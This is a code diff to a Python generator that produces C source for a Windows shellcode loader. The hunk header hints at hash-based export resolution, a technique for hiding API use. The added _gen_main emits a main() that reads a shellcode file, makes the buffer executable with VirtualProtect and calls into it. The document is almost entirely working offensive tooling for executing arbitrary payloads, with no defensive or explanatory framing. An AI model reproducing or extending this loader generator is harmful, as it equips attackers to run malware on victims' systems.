@@ -185,4 +185,59 @@ static void* _resolve_export(void* module, unsigned long hash_target) {
         if self.invocation_method and hasattr(self.invocation_method, 'gen_code'):
             code.append(self.invocation_method.gen_code())
 
+        code.append(self._gen_main())
+
         return "\n".join(code)
+
+    def _gen_main(self):
+        return """
+int main(int argc, char* argv[]) {
+    if (argc < 2) {
+        printf("[ERROR] Usage: loader.exe <shellcode.bin>\\n");
+        return 1;
+    }
+
+    FILE* fp = fopen(argv[1], "rb");
+    if (!fp) {
+        printf("[ERROR] Cannot open shellcode file: %s\\n", argv[1]);
+        return 1;
+    }
+
+    fseek(fp, 0, SEEK_END);
+    unsigned long payload_size = ftell(fp);
+    fseek(fp, 0, SEEK_SET);
+
+    unsigned char* payload = (unsigned char*)malloc(payload_size);
+    if (!payload) {
+        printf("[ERROR] Memory allocation failed\\n");
+        fclose(fp);
+        return 1;
+    }
+
+    if (fread(payload, 1, payload_size, fp) != payload_size) {
+        printf("[ERROR] Failed to read shellcode\\n");
+        free(payload);
+        fclose(fp);
+        return 1;
+    }
+
+    fclose(fp);
+
+    printf("[INFO] Loaded shellcode: %lu bytes\\n", payload_size);
+
+    void* base = (void*)payload;
+
+    if (!VirtualProtect(base, payload_size, PAGE_EXECUTE_READWRITE, &(unsigned long){0})) {
+        printf("[ERROR] VirtualProtect failed\\n");
+        free(payload);
+        return 1;
+    }
+
+    printf("[INFO] Executing shellcode...\\n");
+    ((void (*)())base)();
+
+    printf("[INFO] Shellcode returned\\n");
+    free(payload);
+    return 0;
+}
+"""
